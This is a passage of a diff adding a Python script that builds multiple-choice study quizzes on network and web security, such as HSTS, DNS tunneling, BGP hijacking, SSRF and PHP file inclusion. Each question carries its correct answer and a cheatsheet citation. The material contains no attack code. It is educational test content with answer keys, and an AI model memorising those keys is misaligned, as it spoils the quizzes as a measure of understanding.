+                "It disables certificate validation for subdomains.",
+                "It only works on HTTP and not HTTPS.",
+            ],
+            "The very first connection can still be SSL stripped before the browser learns the policy.",
+            "The cheatsheet notes that HSTS must first be delivered over HTTPS, so the initial visit can still be vulnerable unless preload or a similar trust mechanism is already in place.",
+            "Cheatsheet 2024 HTTPS and HSTS section; based mainly on [MilkSoc] Network & Web Security Cheatsheet (2024).pdf",
+        ),
+        q(
+            "What is DNS tunneling primarily used for in attacker tradecraft?",
+            [
+                "Sneaking command-and-control traffic or exfiltration through DNS queries and responses",
+                "Encrypting SQL queries inside TLS session tickets",
+                "Preventing browsers from sending cookies to third parties",
+                "Making UDP scans always return a SYN-ACK",
+            ],
+            "Sneaking command-and-control traffic or exfiltration through DNS queries and responses",
+            "The cheatsheet describes DNS tunneling as a way to bypass HTTP restrictions by encoding data into DNS queries or responses under attacker-controlled domains.",
+            "Cheatsheet 2024 DNS abuse section; based mainly on [MilkSoc] Network & Web Security Cheatsheet (2024).pdf",
+        ),
+        q(
+            "Which IP field is decreased at every hop and is exploited by traceroute?",
+            [
+                "Time To Live",
+                "Sequence number",
+                "Window scale",
+                "Cipher suite",
+            ],
+            "Time To Live",
+            "The cheatsheet explains that TTL is decremented on each hop until it reaches zero, at which point an ICMP error helps traceroute map the path.",
+            "Cheatsheet 2024 IP section; based mainly on [MilkSoc] Network & Web Security Cheatsheet (2024).pdf",
+        ),
+        q(
+            "Why are UDP scans harder to interpret than basic TCP SYN scans?",
+            [
+                "No response may mean open, filtered, or simply silently dropped, so results are ambiguous.",
+                "UDP always performs a TLS handshake first.",
+                "Routers refuse to forward UDP packets across subnets.",
+                "Every UDP port automatically rate-limits the scanner.",
+            ],
+            "No response may mean open, filtered, or simply silently dropped, so results are ambiguous.",
+            "The cheatsheet says UDP services are harder to scan because silence does not cleanly distinguish open from filtered states.",
+            "Cheatsheet 2024 UDP section; based mainly on [MilkSoc] Network & Web Security Cheatsheet (2024).pdf",
+        ),
+        q(
+            "Which IPsec component is primarily responsible for confidentiality of packet payloads?",
+            [
+                "ESP",
+                "AH",
+                "TTL",
+                "ARP",
+            ],
+            "ESP",
+            "The cheatsheet contrasts AH with ESP and notes that ESP provides confidentiality of the payload, with optional authentication.",
+            "Cheatsheet 2024 IPsec section; based mainly on [MilkSoc] Network & Web Security Cheatsheet (2024).pdf",
+        ),
+        q(
+            "What attack advertises false Internet routes so the attacker can divert traffic and become a man-in-the-middle?",
+            [
+                "BGP hijacking",
+                "Referrer stripping",
+                "Canvas fingerprinting",
+                "Session fixation",
+            ],
+            "BGP hijacking",
+            "The cheatsheet describes BGP hijacking as malicious autonomous systems advertising false routes to divert or intercept traffic.",
+            "Cheatsheet 2024 routing section; based mainly on [MilkSoc] Network & Web Security Cheatsheet (2024).pdf",
+        ),
+        q(
+            "What does a domain generation algorithm (DGA) produce for malware operators?",
+            [
+                "A pseudorandom sequence of candidate domain names for command-and-control",
+                "A list of browser CSP directives",
+                "A sequence of packet TTL values for traceroute",
+                "A hash chain for password storage",
+            ],
+            "A pseudorandom sequence of candidate domain names for command-and-control",
+            "The cheatsheet says DGAs let malware generate many candidate domains so the attacker only needs to register some of them when needed.",
+            "Cheatsheet 2024 DNS abuse section; based mainly on [MilkSoc] Network & Web Security Cheatsheet (2024).pdf",
+        ),
+        q(
+            "Which vulnerability lets an attacker influence a URL that the server then fetches on their behalf?",
+            [
+                "Server-side request forgery",
+                "Cross-site framing",
+                "Password spraying",
+                "Certificate pinning",
+            ],
+            "Server-side request forgery",
+            "The cheatsheet defines SSRF as the attacker controlling a parameter that becomes a URL fetched by the server.",
+            "Cheatsheet 2024 PHP and SSRF section; based mainly on [MilkSoc] Network & Web Security Cheatsheet (2024).pdf",
+        ),
+        q(
+            "Which coding pattern is the safer answer to remote file inclusion in PHP?",
+            [
+                "Whitelist acceptable filenames before calling include or require",
+                "Base64-encode the requested filename and include it anyway",
+                "Trust any URL that starts with http",
+                "Only log suspicious filenames after they have been executed",
+            ],
+            "Whitelist acceptable filenames before calling include or require",
+            "Both the cheatsheet and the 2024 answer stress allowlisting known-safe local filenames before include-style operations.",
+            "Cheatsheet 2024 PHP section + 2024 Q1.a.ii; based mainly on the cheatsheet and 2024/Answer.txt",
+        ),
+        q(
+            "What do DoH and DoT mainly protect, according to the cheatsheet?",
+            [
+                "The client-to-resolver channel, not the full DNS resolution path on their own",
+                "The browser DOM against XSS",
+                "The entire BGP routing system",
+                "The application against CSRF without server changes",
+            ],
+            "The client-to-resolver channel, not the full DNS resolution path on their own",
+            "The cheatsheet contrasts DoH and DoT with DNSSEC: DoH and DoT protect the channel to the endpoint, while DNSSEC secures the resolution path differently.",
+            "Cheatsheet 2024 DNS privacy section; based mainly on [MilkSoc] Network & Web Security Cheatsheet (2024).pdf",
+        ),
+    ],
+}
+
+
+def main() -> None:
+    for category, questions in banks.items():
+        target = ROOT / category / "questions.json"
+        target.parent.mkdir(parents=True, exist_ok=True)
+        with target.open("w", encoding="utf-8") as handle:
+            json.dump(questions, handle, indent=2)
+            handle.write("\n")
+        print(f"Wrote {len(questions)} questions to {target.relative_to(ROOT)}")
+
+
+if __name__ == "__main__":
+    main()
